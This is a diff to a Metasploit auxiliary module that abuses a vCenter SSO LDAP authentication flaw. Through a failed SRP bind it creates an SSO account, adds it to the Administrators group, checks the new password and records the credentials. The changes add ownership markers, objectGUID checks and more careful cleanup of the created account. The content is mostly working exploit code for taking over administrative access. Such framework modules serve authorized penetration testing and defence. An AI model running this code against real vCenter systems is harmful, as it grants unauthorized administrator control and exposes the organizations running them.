@@ -27,8 +27,10 @@ class MetasploitModule < Msf::Auxiliary
           compares protected directory reads before and after an invalid SRP proof.
           The ADD_ADMIN action creates an SSO account and adds it to Administrators.
           DELETE_CREDS removes that account after verification and skips credential
-          database storage. VMware fixes the affected vCenter branches in 8.0 U3m,
-          9.0.2.0300, and 9.1.2.
+          database storage. ADD_ADMIN sends the new password during account creation
+          and verification. Use SSL true and RPORT 636 for LDAPS; the current LDAP
+          client encrypts the connection without verifying the server certificate.
+          VMware fixes the affected vCenter branches in 8.0 U3m, 9.0.2.0300, and 9.1.2.
         },
         'Author' => [
           'mochazz', # Vulnerability discovery
@@ -212,44 +214,68 @@ class MetasploitModule < Msf::Auxiliary
                                       filter: Net::LDAP::Filter.eq('sAMAccountName', username) | Net::LDAP::Filter.eq('userPrincipalName', principal), attributes: ['1.1'])
     fail_with(Failure::BadConfig, "SSO account #{principal} already exists") unless existing[:code] == Net::LDAP::ResultCodeSuccess && existing[:entries].empty?
 
+    # The marker is committed with the LDAP Add, so a lost Add response can be
+    # reconciled without claiming another account that later occupies this DN.
+    account = { dn: user_dn, marker: Rex::Text.rand_text_alphanumeric(32) }
     attributes = {
       'objectClass' => %w[top person organizationalPerson user],
       'cn' => username, 'sn' => Faker::Name.last_name,
-      'sAMAccountName' => username, 'userPrincipalName' => principal, 'userPassword' => password
+      'sAMAccountName' => username, 'userPrincipalName' => principal, 'userPassword' => password,
+      'description' => account[:marker]
     }
-    print_status("Creating SSO account #{principal}")
-    fail_ldap(ldap, 'Create SSO account') unless ldap.add(dn: user_dn, attributes: attributes)
-    created = true
-    record_created_credential(principal, password, Metasploit::Model::Login::Status::UNTRIED, "Created #{user_dn} through the failed SASL bind")
+    created = complete = creation_pending = membership_attempted = false
+    cleanup_succeeded = nil
+    begin
+      print_status("Creating SSO account #{principal}")
+      creation_pending = true
+      added = ldap.add(dn: user_dn, attributes: attributes)
+      creation_pending = false
+      fail_ldap(ldap, 'Create SSO account') unless added
+      created = true
+      unless account_state(ldap, account) == :owned
+        fail_with(Failure::UnexpectedReply, 'The created SSO account could not be identified in the directory read-back')
+      end
+      record_created_credential(principal, password, Metasploit::Model::Login::Status::UNTRIED, "Created #{user_dn} through the failed SASL bind")
 
-    membership_attempted = true
-    fail_ldap(ldap, 'Add SSO account to Administrators') unless ldap.add_attribute(context[:group_dn], 'member', user_dn)
-    membership = directory_search(ldap, base: context[:group_dn], attributes: ['member'])
-    unless membership[:code] == Net::LDAP::ResultCodeSuccess && membership[:entries].any? { |entry| entry[:member].any? { |member| member.casecmp?(user_dn) } }
-      fail_with(Failure::UnexpectedReply, 'The created account was not present in the Administrators group read-back')
+      membership_attempted = true
+      fail_ldap(ldap, 'Add SSO account to Administrators') unless ldap.add_attribute(context[:group_dn], 'member', user_dn)
+      unless administrators_member?(ldap, context[:group_dn], user_dn)
+        fail_with(Failure::UnexpectedReply, 'The created account was not present in the Administrators group read-back')
+      end
+
+      # Verify the new password on another connection so the privileged failed-bind
+      # connection remains available for cleanup.
+      with_directory(auth: { method: :simple, username: user_dn, password: password }) do |login|
+        fail_ldap(login, 'Verify new SSO credentials') unless login.get_operation_result.code == Net::LDAP::ResultCodeSuccess
+      end
+      record_created_credential(principal, password, Metasploit::Model::Login::Status::SUCCESSFUL, 'Password bind and Administrators membership verified')
+      complete = true
+      print_good("Verified SSO administrator #{principal}:#{password}") unless datastore['DELETE_CREDS']
+      print_good('Verified the temporary SSO administrator account') if datastore['DELETE_CREDS']
+    ensure
+      if (created || creation_pending) && (datastore['DELETE_CREDS'] || !complete)
+        cleanup_succeeded = cleanup_created_account(ldap, context, account, membership_attempted, reconnect: creation_pending)
+      end
     end
 
-    # Verify the new password on another connection so the privileged failed-bind
-    # connection remains available for cleanup.
-    with_directory(auth: { method: :simple, username: user_dn, password: password }) do |login|
-      fail_ldap(login, 'Verify new SSO credentials') unless login.get_operation_result.code == Net::LDAP::ResultCodeSuccess
+    # This is outside ensure so a failed rollback cannot replace the original
+    # provisioning exception. Cleanup itself must never call fail_with.
+    if datastore['DELETE_CREDS'] && !cleanup_succeeded
+      fail_with(Failure::UnexpectedReply, "SSO administrator verification succeeded, but cleanup of #{user_dn} was not confirmed; manual cleanup is required")
     end
-    record_created_credential(principal, password, Metasploit::Model::Login::Status::SUCCESSFUL, 'Password bind and Administrators membership verified')
-    complete = true
-    print_good("Verified SSO administrator #{principal}:#{password}") unless datastore['DELETE_CREDS']
-    print_good('Verified the temporary SSO administrator account') if datastore['DELETE_CREDS']
-  ensure
-    remove_created_account(ldap, context[:group_dn], user_dn, membership_attempted) if created && (datastore['DELETE_CREDS'] || !complete)
   end
 
   def record_created_credential(principal, password, status, proof)
     return if datastore['DELETE_CREDS']
 
-    create_credential_and_login(
+    database_active = active_db?
+    login = create_credential_and_login(
       address: rhost, port: rport, protocol: 'tcp', service_name: ssl ? 'ldaps' : 'ldap', workspace_id: myworkspace_id,
       origin_type: :service, module_fullname: fullname, username: principal, private_data: password, private_type: :password,
       status: status, last_attempted_at: Time.now, proof: proof
     )
+    print_warning("Credential storage returned no login record for #{principal} (#{status}); check the Framework database") if database_active && login.nil?
+    login
   end
 
   def fail_ldap(ldap, operation)
@@ -266,13 +292,80 @@ class MetasploitModule < Msf::Auxiliary
     end
   end
 
-  def remove_created_account(ldap, group_dn, user_dn, membership_attempted)
-    if membership_attempted
-      cleanup_operation(ldap, "Remove #{user_dn} from Administrators", [Net::LDAP::ResultCodeNoSuchAttribute]) do
+  def account_state(ldap, account)
+    result = directory_search(ldap, base: account[:dn], attributes: %w[description objectGUID])
+    return :absent if result[:code] == Net::LDAP::ResultCodeNoSuchObject
+
+    unless result[:code] == Net::LDAP::ResultCodeSuccess && result[:entries].length == 1
+      raise DirectoryError, "Ownership of #{account[:dn]} could not be read"
+    end
+
+    entry = result[:entries].first
+    guid = entry[:objectguid].first.presence
+    return :different unless guid && entry[:description].include?(account[:marker]) && (!account[:object_guid] || account[:object_guid] == guid)
+
+    # vmdir's objectGUID is a server-generated, non-user-modifiable attribute.
+    # Retain it in addition to the Add marker to detect a recreated entry.
+    account[:object_guid] ||= guid
+    :owned
+  end
+
+  def administrators_member?(ldap, group_dn, user_dn)
+    result = directory_search(ldap, base: group_dn, attributes: ['member'])
+    unless result[:code] == Net::LDAP::ResultCodeSuccess && result[:entries].length == 1
+      raise DirectoryError, "Administrators membership for #{user_dn} could not be read"
+    end
+
+    result[:entries].first[:member].any? { |member| member.casecmp?(user_dn) }
+  end
+
+  def cleanup_created_account(ldap, context, account, membership_attempted, reconnect: false)
+    return remove_created_account(ldap, context[:group_dn], account, membership_attempted) unless reconnect
+
+    vprint_status("Reconnecting to reconcile the interrupted creation of #{account[:dn]}")
+    with_bypass do |recovery, result|
+      unless result[:check] == Exploit::CheckCode::Vulnerable && result[:base_dn].casecmp?(context[:base_dn])
+        raise DirectoryError, 'A privileged connection to the original naming context could not be recovered'
+      end
+
+      remove_created_account(recovery, context[:group_dn], account, membership_attempted)
+    end
+  rescue Rex::ConnectionError, Rex::TimeoutError, Timeout::Error, IOError, SystemCallError, OpenSSL::SSL::SSLError, Net::LDAP::Error, Rex::Proto::LDAP::SaslSrp::Error, DirectoryError => e
+    elog("Cleanup of #{account[:dn]} failed", error: e)
+    print_warning("Cleanup of #{account[:dn]} failed: #{e.message}; manual cleanup is required")
+    false
+  end
+
+  def remove_created_account(ldap, group_dn, account, membership_attempted)
+    user_dn = account[:dn]
+    state = account_state(ldap, account)
+    if state == :different
+      print_warning("Cleanup of #{user_dn} stopped because the directory entry no longer matches the created account; manual cleanup is required")
+      return false
+    end
+
+    membership_removed = true
+    if membership_attempted && state == :owned
+      membership_removed = cleanup_operation(ldap, "Remove #{user_dn} from Administrators", [Net::LDAP::ResultCodeNoSuchAttribute]) do
         ldap.modify(dn: group_dn, operations: [[:delete, 'member', user_dn]])
       end
     end
-    cleanup_operation(ldap, "Delete #{user_dn}", [Net::LDAP::ResultCodeNoSuchObject]) { ldap.delete(dn: user_dn) }
+
+    # Recheck ownership after modifying the group, before deleting the entry.
+    state = account_state(ldap, account) if state == :owned
+    if state == :different
+      print_warning("Deletion of #{user_dn} stopped because the directory entry changed during cleanup; manual cleanup is required")
+      return false
+    end
+    deleted = state == :absent || cleanup_operation(ldap, "Delete #{user_dn}", [Net::LDAP::ResultCodeNoSuchObject]) { ldap.delete(dn: user_dn) }
+    return false unless membership_removed && deleted
+
+    if account_state(ldap, account) != :absent || (membership_attempted && administrators_member?(ldap, group_dn, user_dn))
+      print_warning("Cleanup of #{user_dn} could not be confirmed by directory read-back; manual cleanup is required")
+      return false
+    end
+
+    true
   end
 
   def cleanup_operation(ldap, description, harmless_codes)
@@ -280,11 +373,14 @@ class MetasploitModule < Msf::Auxiliary
     result = ldap.get_operation_result
     if success || harmless_codes.include?(result.code)
       vprint_good("#{description} completed")
+      true
     else
       print_warning("#{description} failed: #{result.message} (#{result.code}); manual cleanup is required")
+      false
     end
   rescue Rex::ConnectionError, Rex::TimeoutError, Timeout::Error, IOError, SystemCallError, OpenSSL::SSL::SSLError, Net::LDAP::Error => e
     elog("#{description} failed", error: e)
     print_warning("#{description} failed: #{e.message}; manual cleanup is required")
+    false
   end
 end
